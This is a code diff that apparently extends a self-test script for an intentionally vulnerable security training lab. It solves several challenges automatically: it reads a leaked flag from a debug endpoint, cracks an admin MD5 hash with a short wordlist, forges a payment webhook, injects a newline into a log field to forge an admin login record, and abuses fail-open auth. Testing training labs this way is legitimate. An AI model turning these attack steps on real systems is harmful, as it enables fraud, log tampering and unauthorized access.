@@ -163,6 +163,41 @@ def run():
         list(ex.map(redeem, range(12)))
     check("race-coupon", solved("race-coupon"), "")
 
+    # ---- A02 misconfig debug endpoint (discover + flag) ----
+    s, b = call("GET", "/api/lab/misconfig-debug/debug")
+    m = re.search(r"FLAG\{[^}]+\}", b)
+    s2, b2 = call("POST", "/api/challenges/misconfig-debug/submit", {"flag": m.group(0) if m else ""})
+    check("misconfig-debug", bool(m) and json.loads(b2).get("correct") is True and solved("misconfig-debug"), "")
+
+    # ---- A03 dependency confusion ----
+    s, b = call("GET", "/api/lab/supply-depconfusion/resolve?name=vb-internal-utils")
+    m = re.search(r"FLAG\{[^}]+\}", b)
+    s2, b2 = call("POST", "/api/challenges/supply-depconfusion/submit", {"flag": m.group(0) if m else ""})
+    check("supply-depconfusion", bool(m) and json.loads(b2).get("correct") is True and solved("supply-depconfusion"),
+          "untrusted mirror won" if m else "no flag")
+
+    # ---- A04 crack weak MD5 hash ----
+    import hashlib as _hl
+    s, b = call("GET", "/api/lab/crypto-md5/dump")
+    admin_hash = next((u["md5"] for u in json.loads(b)["users"] if u["username"] == "admin"), "")
+    cracked = next((w for w in ["sunshine", "password", "qwerty", "letmein"] if _hl.md5(w.encode()).hexdigest() == admin_hash), "")
+    s2, b2 = call("POST", "/api/challenges/crypto-md5/submit", {"flag": cracked})
+    check("crypto-md5", cracked == "sunshine" and json.loads(b2).get("correct") is True and solved("crypto-md5"),
+          f"cracked={cracked}")
+
+    # ---- A08 forge unverified webhook ----
+    s, b = call("POST", "/api/lab/integrity-webhook/notify", {"event": "payment.succeeded", "account": "you", "amount": 5000})
+    check("integrity-webhook", "FLAG{" in b and solved("integrity-webhook"), f"-> {s}")
+
+    # ---- A09 silent escalation + log injection ----
+    call("POST", "/api/lab/logging-bypass/promote")
+    s, b = call("POST", "/api/lab/logging-bypass/log", {"event": "ok\n2099-01-01 actor=admin action=login detail=forged"})
+    check("logging-bypass", "FLAG{" in b and solved("logging-bypass"), f"-> {s}")
+
+    # ---- A10 fail-open auth (no auth header) ----
+    s, b = call("GET", "/api/lab/exception-failopen/resource")
+    check("exception-failopen", "FLAG{" in b and solved("exception-failopen"), f"-> {s}")
+
     # ---- mode separation ----
     s, d_student = jget("/api/challenges/sqli-auth-bypass")
     s, d_instr = jget("/api/challenges/sqli-auth-bypass?instructor_key=" + INSTR)
